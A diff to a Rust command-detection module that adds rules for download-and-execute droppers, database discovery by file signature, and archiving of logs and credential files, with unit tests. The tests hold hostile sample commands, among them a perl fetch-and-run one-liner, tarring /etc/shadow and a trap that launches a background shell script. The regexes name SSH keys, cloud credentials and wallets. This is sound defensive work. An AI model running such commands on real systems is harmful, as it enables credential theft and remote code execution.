@@ -118,12 +118,28 @@ pub fn credential_hunt(cmd: &str) -> Option<(&'static str, &'static str)> {
     {
         return Some(("high", "cloud metadata credentials requested"));
     }
+    // databases found by their file signature (SQLite header) – collecting local data stores
+    if cmd.contains("SQLite format 3") {
+        return Some(("medium", "search for database files by signature"));
+    }
     if re(&FIND, r#"^(\S*/)?(find|locate|plocate|mlocate|grep|egrep|rg)\s.*(id_rsa|id_ed25519|id_ecdsa|id_dsa|\.aws/credentials|\.aws/\*|-path\s+['"]?\*/\.aws|credentials['"]?\s|\.kube/config|\.git-credentials|\.docker/config\.json|\.pgpass|\.my\.cnf|\.netrc|wallet\.dat|\*\.pem|\*\.key\b|\*\.kdbx|\*\.ppk)"#)
         .is_match(cmd)
     {
         return Some(("medium", "search for key or credential files"));
     }
     None
+}
+
+/// Download-and-run one-liner: a script interpreter fetches something from the network and executes it in the same
+/// command (`python3 -c 'import requests … os.system(…)'`, perl LWP + system) – a classic dropper
+pub fn download_exec(cmd: &str) -> bool {
+    static R: OnceLock<Regex> = OnceLock::new();
+    static NET: OnceLock<Regex> = OnceLock::new();
+    static RUN: OnceLock<Regex> = OnceLock::new();
+    let c = cmd.to_ascii_lowercase();
+    re(&R, r"(^|[\s/])(python[0-9.]*|perl|ruby|php[0-9.]*)\s+(-\S+\s+)*-(c|e|r)\s").is_match(&c)
+        && re(&NET, r#"requests|urllib|urlopen|http\.client|httpx|lwp|net::http|open-uri|file_get_contents\(\s*['"]https?:|curl_exec"#).is_match(&c)
+        && re(&RUN, r"os\.system|subprocess|os\.popen|\bexec\(|\bsystem\(|popen\(|chmod|shell_exec|passthru|`").is_match(&c)
 }
 
 /// Security software discovery: grep/ps/pgrep for at least two security products in one command
@@ -191,7 +207,7 @@ pub fn sensitive_archive(cmd: &str) -> bool {
     let c = cmd.to_ascii_lowercase();
     let packer = re(&PACK, r"^(\S*/)?(tar|zip|7z|7za|gzip|bzip2|xz|zstd|rar)\s|python[0-9.]*\s+(-\S+\s+)*-c\s.*\b(gzip|zipfile|tarfile|bz2|lzma)\b").is_match(&c);
     packer
-        && re(&SECRET, r"(/etc/(passwd|shadow|sudoers|gshadow)\b|/\.ssh/(id_|authorized_keys)|\.bash_history|/\.aws/credentials|wp-config\.php|/\.env\b|\.git-credentials|\.pgpass|\.my\.cnf)")
+        && re(&SECRET, r"(/etc/(passwd|shadow|sudoers|gshadow)\b|/\.ssh/(id_|authorized_keys)|\.bash_history|/\.aws/credentials|wp-config\.php|/\.env\b|\.git-credentials|\.pgpass|\.my\.cnf|/var/log/(wtmp|btmp|lastlog|auth\.log|secure|messages)\b|/var/(spool/)?mail/)")
             .is_match(&c)
 }
 
@@ -376,6 +392,12 @@ mod tests {
         assert!(sensitive_archive("tar czf /tmp/a.tgz /etc/passwd /etc/shadow"));
         assert!(sensitive_archive("python3 -c import gzip; gzip.open('/tmp/x.gz','wb').write(open('/root/.bash_history','rb').read())"));
         assert!(!sensitive_archive("tar czf /backup/www.tgz /var/www/html") && !sensitive_archive("gzip -9 access.log"));
+        assert!(sensitive_archive("zip /tmp/x.zip /var/log/wtmp /var/log/btmp"));
+        assert!(download_exec("python3 -c import requests;import os;s=requests.session();os.system('sh x.sh')"));
+        assert!(download_exec("perl -e use LWP::Simple; getstore('http://x/y','/tmp/y'); system('/tmp/y')"));
+        assert!(!download_exec("python3 -c import requests; print(requests.get('https://x').status_code)"), "download only");
+        assert!(!download_exec("python3 manage.py migrate"));
+        assert_eq!(credential_hunt("bash -c if [[ \"$(head -c 15 x | strings)\" == \"SQLite format 3\" ]]; then echo x; fi").map(|x| x.0), Some("medium"));
         assert!(trap_payload("bash -c trap 'nohup sh /tmp/x &' EXIT"));
         assert!(trap_payload("sh -c trap \"echo x >> /tmp/log\" DEBUG"));
         assert!(!trap_payload("bash -c trap 'rm -f $tmpfile' EXIT") && !trap_payload("trap cleanup EXIT"));
